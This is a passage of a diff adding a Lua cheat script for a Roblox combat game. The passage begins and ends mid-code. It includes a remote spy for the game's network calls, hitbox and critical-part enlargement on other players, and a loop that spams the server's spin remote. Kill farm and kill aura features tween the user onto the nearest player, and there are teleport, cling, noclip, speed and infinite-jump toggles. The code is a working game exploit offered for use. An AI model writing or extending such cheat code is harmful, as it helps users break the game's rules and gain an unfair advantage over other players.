+		button.TextSize = 12
+		button.TextColor3 = Color3.fromRGB(225, 225, 232)
+		button.Parent = parent
+		local corner = Instance.new("UICorner")
+		corner.CornerRadius = UDim.new(0, 6)
+		corner.Parent = button
+		button.MouseButton1Click:Connect(action)
+		return button
+	end
+
+	local function mkBox(parent, placeholder, width, x, y)
+		local box = Instance.new("TextBox")
+		box.Size = UDim2.new(1, -(width or 0), 0, 28)
+		box.Position = UDim2.fromOffset(x or 0, y or 0)
+		box.BackgroundColor3 = Color3.fromRGB(24, 24, 28)
+		box.BorderSizePixel = 0
+		box.PlaceholderText = placeholder
+		box.PlaceholderColor3 = Color3.fromRGB(120, 120, 130)
+		box.Text = ""
+		box.TextXAlignment = Enum.TextXAlignment.Left
+		box.Font = Enum.Font.Code
+		box.TextSize = 13
+		box.TextColor3 = Color3.fromRGB(235, 235, 240)
+		box.ClearTextOnFocus = false
+		box.Parent = parent
+		local corner = Instance.new("UICorner")
+		corner.CornerRadius = UDim.new(0, 6)
+		corner.Parent = box
+		return box
+	end
+
+	local function mkList(parent, y, height)
+		local list = Instance.new("ScrollingFrame")
+		list.Size = UDim2.new(1, 0, 0, height)
+		list.Position = UDim2.fromOffset(0, y)
+		list.BackgroundColor3 = Color3.fromRGB(11, 11, 13)
+		list.BorderSizePixel = 0
+		list.ScrollBarThickness = 6
+		list.CanvasSize = UDim2.new()
+		list.Parent = parent
+		devLayout(list)
+		return list
+	end
+
+	local searchBox = mkBox(assetPage, "weave m1s idle / style name / id", 208, 0, 0)
+
+	local prefixButton
+	prefixButton = mkButton(assetPage, "Prefix: OFF", 0, 0, 100, function() end)
+	prefixButton.Position = UDim2.new(1, -172, 0, 0)
+	prefixButton.MouseButton1Click:Connect(function()
+		DevTools.prefix = not DevTools.prefix
+		prefixButton.Text = DevTools.prefix and "Prefix: ON" or "Prefix: OFF"
+	end)
+
+	local searchButton = mkButton(assetPage, "Search", 0, 0, 64, function() end)
+	searchButton.Position = UDim2.new(1, -64, 0, 0)
+	searchButton.MouseButton1Click:Connect(function() DevTools.search(searchBox.Text) end)
+	searchBox.FocusLost:Connect(function(enter)
+		if enter then DevTools.search(searchBox.Text) end
+	end)
+
+	local catRow = Instance.new("Frame")
+	catRow.Size = UDim2.new(1, 0, 0, 26)
+	catRow.Position = UDim2.fromOffset(0, 32)
+	catRow.BackgroundTransparency = 1
+	catRow.Parent = assetPage
+
+	local function mkCategory(key, text, x)
+		local button = mkButton(catRow, text, x, 0, 70, function() end)
+		button.BackgroundColor3 = currentAccent
+		button.MouseButton1Click:Connect(function()
+			DevTools.categories[key] = not DevTools.categories[key]
+			button.BackgroundColor3 = DevTools.categories[key] and currentAccent or Color3.fromRGB(30, 30, 35)
+		end)
+	end
+	mkCategory("M1", "M1s", 0)
+	mkCategory("Weave", "Weaves", 76)
+	mkCategory("Idle", "Idles", 152)
+
+	local styleButton = mkButton(catRow, "Style: All", 228, 0, 150, function() end)
+	styleButton.MouseButton1Click:Connect(function()
+		local options = { "All Styles" }
+		for _, name in ipairs(stylePackNames) do options[#options + 1] = name end
+		local current = 1
+		for index, name in ipairs(options) do
+			if name == DevTools.styleFilter then
+				current = index
+				break
+			end
+		end
+		current = (current % #options) + 1
+		DevTools.styleFilter = options[current]
+		styleButton.Text = "Style: " .. (DevTools.styleFilter == "All Styles" and "All" or DevTools.styleFilter)
+	end)
+
+	local assetList = mkList(assetPage, 62, 240)
+	DevTools.assetList = assetList
+
+	DevTools.renderResult = function(label, id)
+		devRow(assetList, label .. " -> " .. id, function()
+			devCopy(DevTools.prefix and ("rbxassetid://" .. tostring(id)) or tostring(id))
+		end)
+	end
+
+	local assetFooter = Instance.new("Frame")
+	assetFooter.Size = UDim2.new(1, 0, 0, 26)
+	assetFooter.Position = UDim2.new(0, 0, 1, -26)
+	assetFooter.BackgroundTransparency = 1
+	assetFooter.Parent = assetPage
+
+	mkButton(assetFooter, "Copy All", 0, 0, 80, function()
+		local lines = {}
+		for _, entry in ipairs(DevTools.results) do
+			lines[#lines + 1] = (DevTools.prefix and "rbxassetid://" or "") .. entry.id
+		end
+		if #lines == 0 then notify("Nothing to copy") return end
+		devCopy(table.concat(lines, "\n"))
+	end)
+
+	mkButton(assetFooter, "Copy as Pack", 86, 0, 100, function()
+		local grouped, order = {}, {}
+		for _, entry in ipairs(DevTools.results) do
+			local style, kind = entry.label:match("^(.-) | (.-)$")
+			if style and kind then
+				if not grouped[style] then
+					grouped[style] = { Punches = {}, Weaves = {} }
+					order[#order + 1] = style
+				end
+				local bucket = grouped[style]
+				if kind:find("M1", 1, true) then
+					bucket.Punches[#bucket.Punches + 1] = entry.id
+				elseif kind:find("Weave", 1, true) then
+					bucket.Weaves[#bucket.Weaves + 1] = entry.id
+				elseif kind:find("Idle", 1, true) then
+					bucket.Idle = entry.id
+				end
+			end
+		end
+		if #order == 0 then notify("Search styles first") return end
+		local lines = {}
+		for _, style in ipairs(order) do
+			local bucket = grouped[style]
+			lines[#lines + 1] = ' ["' .. style .. '"] = {'
+			local function list(key, values)
+				if #values == 0 then return end
+				local quoted = {}
+				for _, id in ipairs(values) do quoted[#quoted + 1] = '"' .. id .. '"' end
+				lines[#lines + 1] = "  " .. key .. " = { " .. table.concat(quoted, ", ") .. " },"
+			end
+			list("Punches", bucket.Punches)
+			list("Weaves", bucket.Weaves)
+			if bucket.Idle then lines[#lines + 1] = '  Idle = "' .. bucket.Idle .. '",' end
+			lines[#lines + 1] = " },"
+		end
+		devCopy(table.concat(lines, "\n"))
+	end)
+
+	mkButton(assetFooter, "Save .txt", 192, 0, 80, function()
+		local lines = {}
+		for _, entry in ipairs(DevTools.results) do
+			lines[#lines + 1] = entry.label .. " = " .. (DevTools.prefix and "rbxassetid://" or "") .. entry.id
+		end
+		if #lines == 0 then notify("Nothing to save") return end
+		devSave(lines, "asset_ids.txt")
+	end)
+
+	mkButton(assetFooter, "Clear", 278, 0, 70, function()
+		DevTools.results = {}
+		devClearList(assetList)
+	end)
+
+	local remoteFilter = mkBox(remotePage, "filter remotes", 210, 0, 0)
+	remoteFilter:GetPropertyChangedSignal("Text"):Connect(function()
+		DevTools.filter = remoteFilter.Text
+		DevTools.applyRemoteFilter()
+	end)
+
+	local remoteList = mkList(remotePage, 36, 268)
+	DevTools.remoteList = remoteList
+
+	local watchButton
+	watchButton = mkButton(remotePage, "Watch", 0, 0, 80, function() end)
+	watchButton.Position = UDim2.new(1, -206, 0, 0)
+	watchButton.MouseButton1Click:Connect(function()
+		if DevTools.watcher then
+			DevTools.stopWatcher()
+			watchButton.Text = "Watch"
+			notify("Watcher stopped")
+		else
+			DevTools.startWatcher()
+			watchButton.Text = "Watching"
+			notify("Watching for new remotes")
+		end
+	end)
+
+	local spyButton
+	spyButton = mkButton(remotePage, "Start Spy", 0, 0, 90, function() end)
+	spyButton.Position = UDim2.new(1, -120, 0, 0)
+	spyButton.MouseButton1Click:Connect(function()
+		if DevTools.spyRestores then
+			DevTools.stopSpy()
+			spyButton.Text = "Start Spy"
+		elseif DevTools.startSpy() then
+			spyButton.Text = "Stop Spy"
+		end
+	end)
+
+	local remoteFooter = Instance.new("Frame")
+	remoteFooter.Size = UDim2.new(1, 0, 0, 26)
+	remoteFooter.Position = UDim2.new(0, 0, 1, -26)
+	remoteFooter.BackgroundTransparency = 1
+	remoteFooter.Parent = remotePage
+
+	mkButton(remoteFooter, "Scan", 0, 0, 70, function() DevTools.scan() end)
+	mkButton(remoteFooter, "Copy All", 76, 0, 82, function()
+		local lines = {}
+		for _, entry in ipairs(DevTools.remotes) do
+			lines[#lines + 1] = entry.path .. " [" .. entry.method .. "]"
+		end
+		if #lines == 0 then notify("Nothing to copy") return end
+		devCopy(table.concat(lines, "\n"))
+	end)
+	mkButton(remoteFooter, "Save .txt", 164, 0, 82, function()
+		local lines = {}
+		for _, entry in ipairs(DevTools.remotes) do
+			lines[#lines + 1] = devSnippet(entry.path, entry.method, entry.args)
+			lines[#lines + 1] = ""
+		end
+		if #lines == 0 then notify("Nothing to save") return end
+		devSave(lines, "remotes.txt")
+	end)
+	mkButton(remoteFooter, "Clear", 252, 0, 70, function()
+		DevTools.remotes = {}
+		DevTools.seen = {}
+		devClearList(remoteList)
+	end)
+
+	selectTab("asset")
+end
+
+CATEGORY_TERMS = {
+	m1 = { "m1", "m1s", "punch", "punches", "attack", "jab" },
+	weave = { "weave", "weaves", "dodge", "slip" },
+	idle = { "idle", "idles", "stance", "stand" },
+}
+
+function termHits(term, list)
+	for _, candidate in ipairs(list) do
+		if candidate == term or candidate:find(term, 1, true) then return true end
+	end
+	return false
+end
+
+function DevTools.search(raw)
+	if not DevTools.gui then return end
+	local text = string.lower(tostring(raw or ""))
+	local terms = {}
+	for term in text:gmatch("[^%s,]+") do terms[#terms + 1] = term end
+	if #terms == 0 then
+		notify("Type something to search")
+		return
+	end
+
+	local wantM1, wantWeave, wantIdle = false, false, false
+	for _, term in ipairs(terms) do
+		if termHits(term, CATEGORY_TERMS.m1) then wantM1 = true end
+		if termHits(term, CATEGORY_TERMS.weave) then wantWeave = true end
+		if termHits(term, CATEGORY_TERMS.idle) then wantIdle = true end
+	end
+	if not (wantM1 or wantWeave or wantIdle) then
+		wantM1, wantWeave, wantIdle = true, true, true
+	end
+	wantM1 = wantM1 and DevTools.categories.M1
+	wantWeave = wantWeave and DevTools.categories.Weave
+	wantIdle = wantIdle and DevTools.categories.Idle
+	if not (wantM1 or wantWeave or wantIdle) then
+		notify("Every category is off")
+		return
+	end
+
+	DevTools.results = {}
+	devClearList(DevTools.assetList)
+
+	local count = 0
+	local limit = 700
+
+	local function push(label, id)
+		if count >= limit then return end
+		count = count + 1
+		DevTools.results[#DevTools.results + 1] = { label = label, id = tostring(id) }
+		DevTools.renderResult(label, tostring(id))
+	end
+
+	for _, term in ipairs(terms) do
+		if term:match("^%d+$") then push("id", term) end
+	end
+
+	local names = {}
+	for name in pairs(STYLE_PACKS) do names[#names + 1] = name end
+	table.sort(names)
+
+	local hits = {}
+	local anyStyleHit = false
+	for _, name in ipairs(names) do
+		local lower = string.lower(name)
+		for _, term in ipairs(terms) do
+			if lower:find(term, 1, true) then
+				hits[name] = true
+				anyStyleHit = true
+				break
+			end
+		end
+	end
+
+	for _, name in ipairs(names) do
+		local allowed = (not anyStyleHit or hits[name])
+			and (DevTools.styleFilter == "All Styles" or DevTools.styleFilter == name)
+		if allowed then
+			local pack = STYLE_PACKS[name]
+			if wantM1 then
+				for index, id in ipairs(pack.Punches) do
+					push(name .. " | M1 #" .. index, id)
+				end
+			end
+			if wantWeave then
+				for index, id in ipairs(pack.Weaves) do
+					push(name .. " | Weave " .. (WEAVE_DIRS[index] or tostring(index)), id)
+				end
+			end
+			if wantIdle and pack.Idle then
+				push(name .. " | Idle", pack.Idle)
+			end
+		end
+	end
+
+	local combat = Style.combatAnimations()
+	if combat then
+		for _, child in ipairs(combat:GetDescendants()) do
+			if child:IsA("Animation") then
+				local id = tostring(child.AnimationId):match("(%d+)$")
+				if id then
+					local nameLower = string.lower(child.Name)
+					local path = string.lower(child:GetFullName())
+					local hit = false
+					for _, term in ipairs(terms) do
+						if nameLower:find(term, 1, true) or path:find(term, 1, true) then
+							hit = true
+							break
+						end
+					end
+					if hit then push("game | " .. child:GetFullName(), id) end
+				end
+			end
+		end
+	end
+
+	if count == 0 then push("no matches", "-") end
+	notify(count .. " result(s)")
+end
+
+function DevTools.close()
+	if not DevTools.open then return end
+	DevTools.open = false
+	DevTools.stopSpy()
+	DevTools.stopWatcher()
+	DevTools.destroy()
+	if elements.devTools then
+		pcall(function() elements.devTools:Set(false) end)
+	end
+end
+
+function DevTools.show()
+	if DevTools.open then return end
+	DevTools.open = true
+	DevTools.build()
+	if #DevTools.remotes > 0 then
+		for _, entry in ipairs(DevTools.remotes) do DevTools.renderRemote(entry) end
+		DevTools.applyRemoteFilter()
+	end
+end
+
+function critPart(char)
+	if not char then return nil end
+	return char:FindFirstChild("Torso")
+		or char:FindFirstChild("UpperTorso")
+		or char:FindFirstChild("LowerTorso")
+end
+
+function resetCrit(char)
+	local data = saved.crits[char]
+	if not data then return end
+	local part = data.part
+	if part and part.Parent then
+		pcall(function()
+			part.Size = data.size
+			part.Transparency = data.transparency
+			part.Material = data.material
+		end)
+	end
+	saved.crits[char] = nil
+end
+
+function applyCrit(char)
+	local part = critPart(char)
+	if not part or not part:IsA("BasePart") then return end
+	local data = saved.crits[char]
+	if not data or data.part ~= part then
+		if data then resetCrit(char) end
+		data = {
+			part = part,
+			size = part.Size,
+			transparency = part.Transparency,
+			material = part.Material,
+		}
+		saved.crits[char] = data
+	end
+	local target = Vector3.new(state.critSize, state.critSize, state.critSize)
+	if (part.Size - target).Magnitude > 0.05 then
+		pcall(function() part.Size = target end)
+	end
+	if math.abs(part.Transparency - state.critTransparency) > 0.02 then
+		pcall(function() part.Transparency = state.critTransparency end)
+	end
+	if part.Material ~= Enum.Material.SmoothPlastic then
+		pcall(function() part.Material = Enum.Material.SmoothPlastic end)
+	end
+end
+
+function isKnocked(char)
+	local hum = char and char:FindFirstChildOfClass("Humanoid")
+	if not hum then return true end
+	if hum.Health <= 0 then return true end
+	local ok, humState = pcall(function() return hum:GetState() end)
+	if ok and (humState == Enum.HumanoidStateType.Ragdoll or humState == Enum.HumanoidStateType.Physics) then
+		return true
+	end
+	if hum.PlatformStand then return true end
+	return false
+end
+
+function resetHitbox(char)
+	local data = saved.hitboxes[char]
+	saved.hitboxes[char] = nil
+	local hrp = char and char:FindFirstChild("HumanoidRootPart")
+	if not hrp then return end
+	local size = data and data.size or Vector3.new(2, 2, 1)
+	local transparency = data and data.transparency or 1
+	local canCollide = data and data.canCollide or true
+	local color = data and data.color or Color3.fromRGB(163, 162, 165)
+	local material = data and data.material or Enum.Material.SmoothPlastic
+	pcall(function()
+		hrp.Size = size
+		hrp.Transparency = transparency
+		hrp.CanCollide = canCollide
+		hrp.Color = color
+		hrp.Material = material
+	end)
+end
+
+function applyHitbox(char)
+	local hrp = char and char:FindFirstChild("HumanoidRootPart")
+	if not hrp then return end
+	local data = saved.hitboxes[char]
+	if not data or data.part ~= hrp then
+		if data then resetHitbox(char) end
+		data = {
+			part = hrp,
+			size = hrp.Size,
+			transparency = hrp.Transparency,
+			canCollide = hrp.CanCollide,
+			color = hrp.Color,
+			material = hrp.Material,
+		}
+		saved.hitboxes[char] = data
+	end
+	local target = Vector3.new(state.hitboxSize, state.hitboxSize, state.hitboxSize)
+	if (hrp.Size - target).Magnitude > 0.05 then
+		pcall(function() hrp.Size = target end)
+	end
+	if math.abs(hrp.Transparency - state.hitboxTransparency) > 0.02 then
+		pcall(function() hrp.Transparency = state.hitboxTransparency end)
+	end
+	if hrp.CanCollide then pcall(function() hrp.CanCollide = false end) end
+	if hrp.Material ~= Enum.Material.SmoothPlastic then
+		pcall(function() hrp.Material = Enum.Material.SmoothPlastic end)
+	end
+end
+
+task.spawn(function()
+	while alive do
+		for char, data in pairs(saved.crits) do
+			if not data.part or not data.part.Parent or not char.Parent then
+				saved.crits[char] = nil
+			end
+		end
+		for char, data in pairs(saved.hitboxes) do
+			if not data.part or not data.part.Parent or not char.Parent then
+				saved.hitboxes[char] = nil
+			end
+		end
+
+		if state.hitbox or state.critLegit then
+			local myRoot = rootPart()
+			for _, plr in ipairs(Players:GetPlayers()) do
+				if plr ~= player and plr.Character then
+					local char = plr.Character
+					local hrp = char:FindFirstChild("HumanoidRootPart")
+					local knocked = isKnocked(char)
+
+					if state.critLegit then
+						if knocked then resetCrit(char) else applyCrit(char) end
+					end
+
+					if state.hitbox then
+						local shouldApply = not knocked
+						-- smart hitbox: only while on, only for knocked targets, only inside the fixed range
+						if shouldApply and state.smartHitbox then
+							shouldApply = knocked
+								and myRoot ~= nil
+								and hrp ~= nil
+								and (hrp.Position - myRoot.Position).Magnitude <= SMART_HITBOX_RANGE
+						end
+						if shouldApply then applyHitbox(char) else resetHitbox(char) end
+					end
+				end
+			end
+		end
+		task.wait(0.2)
+	end
+end)
+
+function startAutoWeave()
+	if Threads.weave then return end
+	Threads.weave = task.spawn(function()
+		while alive and state.autoWeave do
+			fireWeave(true)
+			task.wait(math.max(state.weaveDelay, 0.05))
+		end
+		Threads.weave = nil
+	end)
+end
+
+function stopAutoWeave()
+	if Threads.weave then
+		task.cancel(Threads.weave)
+		Threads.weave = nil
+	end
+end
+
+-- ===== auto spin =====
+function spinOnce()
+	pcall(function()
+		ReplicatedStorage:WaitForChild("Remotes"):WaitForChild("SpinService"):WaitForChild("RF"):WaitForChild("Spin"):InvokeServer()
+	end)
+end
+
+function startAutoSpin()
+	if Threads.spin then return end
+	Threads.spin = task.spawn(function()
+		while alive and state.autoSpin do
+			task.spawn(spinOnce)
+			task.wait(math.max(tonumber(state.spinDelay) or 0.01, 0.01))
+		end
+		Threads.spin = nil
+	end)
+end
+
+function stopAutoSpin()
+	if Threads.spin then
+		task.cancel(Threads.spin)
+		Threads.spin = nil
+	end
+end
+-- ===== end auto spin =====
+
+-- ===== auto leave =====
+AutoLeave = { on = false, busy = false }
+
+function autoLeaveKey(key, hold)
+	pcall(function()
+		VirtualInputManager:SendKeyEvent(true, key, false, game)
+	end)
+	task.wait(hold or 0.01)
+	pcall(function()
+		VirtualInputManager:SendKeyEvent(false, key, false, game)
+	end)
+end
+
+function AutoLeave.Run()
+	if AutoLeave.busy then return end
+	AutoLeave.busy = true
+	task.spawn(function()
+		autoLeaveKey(Enum.KeyCode.Escape, 0.01)
+		task.wait(0.01)
+		autoLeaveKey(Enum.KeyCode.L, 0.01)
+		task.wait(0.01)
+		autoLeaveKey(Enum.KeyCode.Return, 0.01)
+		task.wait(0.01)
+		AutoLeave.busy = false
+	end)
+end
+
+function AutoLeave.Start()
+	if AutoLeave.on then return end
+	AutoLeave.on = true
+	track(UserInputService.InputBegan:Connect(function(input)
+		if not AutoLeave.on then return end
+		if input.KeyCode ~= Enum.KeyCode.RightControl then return end
+		AutoLeave.Run()
+	end))
+end
+
+function AutoLeave.Stop()
+	AutoLeave.on = false
+end
+-- ===== end auto leave =====
+
+weaveGlideConns = {}
+function applyWeaveGlide(char)
+	for _, conn in ipairs(weaveGlideConns) do
+		pcall(function() conn:Disconnect() end)
+	end
+	table.clear(weaveGlideConns)
+
+	local hrp = char and char:WaitForChild("HumanoidRootPart", 5)
+	if not hrp then return end
+	local watched = {}
+
+	local function onWeaveMove(bodyPosition)
+		if not bodyPosition:IsA("BodyPosition") then return end
+		CP.holdUntil = math.max(CP.holdUntil, os.clock() + 0.35)
+		if watched[bodyPosition] then return end
+		watched[bodyPosition] = true
+
+		local function adjust()
+			if not state.weaveGlide then return end
+			if not bodyPosition.Parent or not hrp.Parent then return end
+			local current = hrp.Position
+			local dir = bodyPosition.Position - current
+			if dir.Magnitude < 0.1 then return end
+			task.defer(function()
+				if bodyPosition.Parent and hrp.Parent then
+					bodyPosition.Position = current + dir.Unit * state.weaveDistance
+					pcall(function() bodyPosition.MaxForce = Vector3.new(30000, 30000, 30000) end)
+				end
+			end)
+		end
+
+		table.insert(weaveGlideConns, bodyPosition:GetPropertyChangedSignal("Position"):Connect(adjust))
+		adjust()
+	end
+
+	local existing = hrp:FindFirstChild("WeaveMove")
+	if existing then onWeaveMove(existing) end
+	table.insert(weaveGlideConns, hrp.ChildAdded:Connect(function(child)
+		if child.Name == "WeaveMove" then onWeaveMove(child) end
+	end))
+end
+
+fistsConn = nil
+
+function startFists()
+	if Threads.fists then return end
+	Threads.fists = task.spawn(function()
+		local watched
+		while alive and (state.alwaysFists or state.killAura) do
+			local char = character()
+			if char ~= watched then
+				if fistsConn then
+					fistsConn:Disconnect()
+					fistsConn = nil
+				end
+				watched = char
+				lastUnequip = os.clock()
+				if char then
+					fistsConn = char.ChildRemoved:Connect(function(child)
+						if child:IsA("Tool") and FIST_TOOL_NAMES[child.Name] then lastUnequip = os.clock() end
+					end)
+				end
+			end
+			local backpack = player:FindFirstChildOfClass("Backpack")
+			if char and char.Parent and backpack and not hasFistTool(char)
+				and os.clock() - lastUnequip >= state.fistsDelay then
+				for _, tool in ipairs(backpack:GetChildren()) do
+					if tool:IsA("Tool") and FIST_TOOL_NAMES[tool.Name] then
+						pcall(function() tool.Parent = char end)
+						break
+					end
+				end
+			end
+			task.wait(0.05)
+		end
+		Threads.fists = nil
+	end)
+end
+
+function stopFists()
+	if Threads.fists then
+		task.cancel(Threads.fists)
+		Threads.fists = nil
+	end
+	if fistsConn then
+		pcall(function() fistsConn:Disconnect() end)
+		fistsConn = nil
+	end
+end
+
+function refreshFists()
+	if not alive then return end
+	if state.alwaysFists or state.killAura then
+		startFists()
+	else
+		stopFists()
+	end
+end
+
+playerNames = {}
+for _, plr in ipairs(Players:GetPlayers()) do
+	if plr ~= player then table.insert(playerNames, plr.Name) end
+end
+table.sort(playerNames)
+if #playerNames == 0 then playerNames = { "(no players)" } end
+
+selectedPlayerName = playerNames[1]
+
+function getSelectedPlayer()
+	return selectedPlayerName and Players:FindFirstChild(selectedPlayerName)
+end
+
+function refreshPlayerDropdown()
+	local names = {}
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player then table.insert(names, plr.Name) end
+	end
+	table.sort(names)
+	if #names == 0 then names = { "(no players)" } end
+	if elements.followTarget then
+		pcall(function() elements.followTarget:SetValues(names) end)
+	end
+end
+
+function findNearestBot()
+	local myRoot = rootPart()
+	if not myRoot then return nil end
+	local best, bestDistance
+	for _, item in ipairs(workspace:GetDescendants()) do
+		if item:IsA("Model") and not Players:GetPlayerFromCharacter(item) then
+			local lowerName = item.Name:lower()
+			if lowerName:find("npc", 1, true) or lowerName:find("dummy", 1, true) then
+				local hum = item:FindFirstChildOfClass("Humanoid")
+				local root = item:FindFirstChild("HumanoidRootPart")
+				if hum and hum.Health > 0 and root then
+					local distance = (root.Position - myRoot.Position).Magnitude
+					if not bestDistance or distance < bestDistance then
+						best, bestDistance = item, distance
+					end
+				end
+			end
+		end
+	end
+	return best
+end
+
+function currentFollowTarget()
+	if state.followPlayer then
+		local target = getSelectedPlayer()
+		return target and target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+	elseif state.followBot then
+		local bot = findNearestBot()
+		return bot and bot:FindFirstChild("HumanoidRootPart")
+	end
+	return nil
+end
+
+function clingOffset(targetRoot)
+	if not targetRoot then return nil end
+	if state.clingMode == "Above Head" then
+		local model = targetRoot.Parent
+		local head = model and model:FindFirstChild("Head")
+		local base = head and head.Position or (targetRoot.Position + Vector3.new(0, 1.5, 0))
+		return CFrame.new(base + Vector3.new(0, state.followHeight + 1, 0))
+	end
+	return targetRoot.CFrame * CFrame.new(0, state.followHeight, state.followDistance)
+end
+
+function clingTo(targetRoot)
+	local root = rootPart()
+	if not root or not targetRoot then return false end
+	local destination = clingOffset(targetRoot)
+	if not destination then return false end
+	if state.followSpin then
+		root.CFrame = destination
+	else
+		root.CFrame = CFrame.new(destination.Position) * root.CFrame.Rotation
+	end
+	root.AssemblyLinearVelocity = Vector3.zero
+	return true
+end
+
+function snapToFollow()
+	local targetRoot = currentFollowTarget()
+	if targetRoot then clingTo(targetRoot) end
+end
+
+function teleportToTarget()
+	local targetRoot = currentFollowTarget()
+	if not targetRoot then
+		local target = getSelectedPlayer()
+		targetRoot = target and target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+	end
+	if not targetRoot then
+		notify("Pick a player from the player list")
+		return
+	end
+	local root = rootPart()
+	if not root then return end
+	local destination = clingOffset(targetRoot)
+	if not destination then return end
+	root.CFrame = destination
+	root.AssemblyLinearVelocity = Vector3.zero
+	notify("Teleported")
+end
+
+farmPositions = {
+	["Left Spot"] = Vector3.new(-74.457, 4.57, -4.572),
+	["Right Spot"] = Vector3.new(-83.544, 4.57, -6.436),
+	["Left Spot V2"] = Vector3.new(-26.068, 4.57, -3.77),
+	["Right Spot V2"] = Vector3.new(-35.282, 4.57, -4.09),
+}
+padNames = { "Left Spot", "Right Spot", "Left Spot V2", "Right Spot V2" }
+selectedPad = padNames[1]
+
+function stopFarmTween()
+	if Threads.farmTween then
+		pcall(function() Threads.farmTween:Cancel() end)
+		Threads.farmTween = nil
+	end
+end
+
+function teleportFarmPad(name)
+	local root = rootPart()
+	local position = farmPositions[name]
+	if root and position then
+		stopFarmTween()
+		root.CFrame = CFrame.new(position)
+		root.AssemblyLinearVelocity = Vector3.zero
+	end
+end
+
+function tweenFarmPad(name)
+	local root = rootPart()
+	local position = farmPositions[name]
+	if not root or not position then return end
+	stopFarmTween()
+	local distance = (root.Position - position).Magnitude
+	local duration = math.max(distance / math.max(state.farmTweenSpeed, 1), 0.1)
+	Threads.farmTween = TweenService:Create(
+		root,
+		TweenInfo.new(duration, Enum.EasingStyle.Linear),
+		{ CFrame = CFrame.new(position) }
+	)
+	Threads.farmTween:Play()
+end
+
+function nearestTarget()
+	local myRoot = rootPart()
+	if not myRoot then return nil end
+	local best, bestDist
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player then
+			local char = plr.Character
+			local hum = char and char:FindFirstChildOfClass("Humanoid")
+			local hrp = char and char:FindFirstChild("HumanoidRootPart")
+			if char and hum and hum.Health > 0 and hrp then
+				local dist = (hrp.Position - myRoot.Position).Magnitude
+				if not bestDist or dist < bestDist then
+					best, bestDist = plr, dist
+				end
+			end
+		end
+	end
+	return best
+end
+
+function stopKillFarm()
+	if Threads.killFarmTween then
+		pcall(function() Threads.killFarmTween:Cancel() end)
+		Threads.killFarmTween = nil
+	end
+	if Threads.killFarm then
+		task.cancel(Threads.killFarm)
+		Threads.killFarm = nil
+	end
+end
+
+-- destination used by kill farm, honours the cling dropdown
+function killFarmOffset(targetRoot)
+	if not targetRoot then return nil end
+	if state.killFarmCling == "Above Head" then
+		local model = targetRoot.Parent
+		local head = model and model:FindFirstChild("Head")
+		local base = head and head.Position or (targetRoot.Position + Vector3.new(0, 1.5, 0))
+		return CFrame.new(base + Vector3.new(0, state.followHeight + 1, 0))
+	end
+	return targetRoot.CFrame * CFrame.new(0, state.followHeight, state.followDistance)
+end
+
+function startKillFarm()
+	if Threads.killFarm then return end
+	Threads.killFarm = task.spawn(function()
+		while alive and state.killFarm do
+			local target = nearestTarget()
+			local myRoot = rootPart()
+			local targetChar = target and target.Character
+			local targetRoot = targetChar and targetChar:FindFirstChild("HumanoidRootPart")
+			if myRoot and targetRoot then
+				local destination = killFarmOffset(targetRoot)
+				if destination then
+					local distance = (myRoot.Position - destination.Position).Magnitude
+					if distance > 1 then
+						if Threads.killFarmTween then Threads.killFarmTween:Cancel() end
+						local duration = math.max(distance / math.max(state.killFarmTweenSpeed, 1), 0.1)
+						Threads.killFarmTween = TweenService:Create(
+							myRoot,
+							TweenInfo.new(duration, Enum.EasingStyle.Linear),
+							{ CFrame = destination }
+						)
+						Threads.killFarmTween:Play()
+					end
+					if state.heavyStomp and (myRoot.Position - targetRoot.Position).Magnitude <= STOMP_RANGE then
+						triggerStompMultiplier()
+					end
+				end
+			end
+			task.wait(0.15)
+		end
+		Threads.killFarm = nil
+	end)
+end
+
+task.spawn(function()
+	while alive do
+		if state.killFarm and state.killFarmWeaveOn then
+			fireWeave(true)
+			task.wait(math.max(state.killFarmWeave, 0.05))
+		else
+			task.wait(0.1)
+		end
+	end
+end)
+
+reg("noclip", MainLeft:AddToggle("NoClip", { Text = "No Clip", Default = false, Callback = setNoclip }))
+
+reg("walkSpeed", MainLeft:AddToggle("WalkSpeed", {
+	Text = "Walk Speed", Default = false,
+	Callback = function(value)
+		state.walkSpeed = value
+		if value then
+			applyWalkSpeed()
+		else
+			local hum = humanoid()
+			if hum then hum.WalkSpeed = 16 end
+		end
+	end,
+}))
+
+reg("walkSpeedValue", MainLeft:AddSlider("WalkSpeedValue", {
+	Text = "Walk Speed Value", Default = 16, Min = 1, Max = 100, Rounding = 2,
+	Callback = function(value) state.walkSpeedValue = value; applyWalkSpeed() end,
+}))
+
+reg("jumpPower", MainLeft:AddToggle("JumpPower", {
+	Text = "Jump Power", Default = false,
+	Callback = function(value)
+		state.jumpPower = value
+		if value then
+			applyJumpPower()
+		else
+			local hum = humanoid()
+			if hum then hum.JumpPower = 50 end
+		end
+	end,
+}))
+reg("jumpPowerValue", MainLeft:AddSlider("JumpPowerValue", {
+	Text = "Jump Power Value", Default = 50, Min = 1, Max = 500, Rounding = 1,
+	Callback = function(value) state.jumpPowerValue = value; applyJumpPower() end,
+}))
+reg("infiniteJump", MainLeft:AddToggle("InfiniteJump", {
+	Text = "Infinite Jump", Default = false, Callback = setInfiniteJump,
+}))
+
+reg("headless", MainRight:AddToggle("Headless", { Text = "Headless", Default = false, Callback = setHeadless }))
+reg("removeAccessories", MainRight:AddToggle("RemoveAccessories", {
+	Text = "Remove Accessories", Default = false, Callback = setAccessoriesHidden,
+}))
+reg("lowGraphics", MainRight:AddToggle("Low Graphics", {
+	Text = "Low Graphics", Default = false, Callback = setLowGraphics,
+}))
+
+reg("fov", MainRight:AddToggle("FOVChanger", {
+	Text = "FOV Changer", Default = false,
+	Callback = function(value)
+		state.fov = value
+		local camera = workspace.CurrentCamera
+		if value then
+			if camera and saved.fov == nil then saved.fov = camera.FieldOfView end
+			applyFOV()
+		else
+			if camera and saved.fov ~= nil then camera.FieldOfView = saved.fov end
+			saved.fov = nil
+		end
+	end,
+}))
+
+reg("fovValue", MainRight:AddSlider("FOVValue", {
+	Text = "FOV Value", Default = 70, Min = 1, Max = 120, Rounding = 2,
+	Callback = function(value) state.fovValue = value; applyFOV() end,
+}))
+
+reg("damageNumbers", MainRight:AddToggle("DamageNumbers", {
+	Text = "Damage Numbers", Default = false,
+	Callback = function(value) state.damageNumbers = value end,
+}))
+
+reg("healthESP", MainRight:AddToggle("HealthESP", {
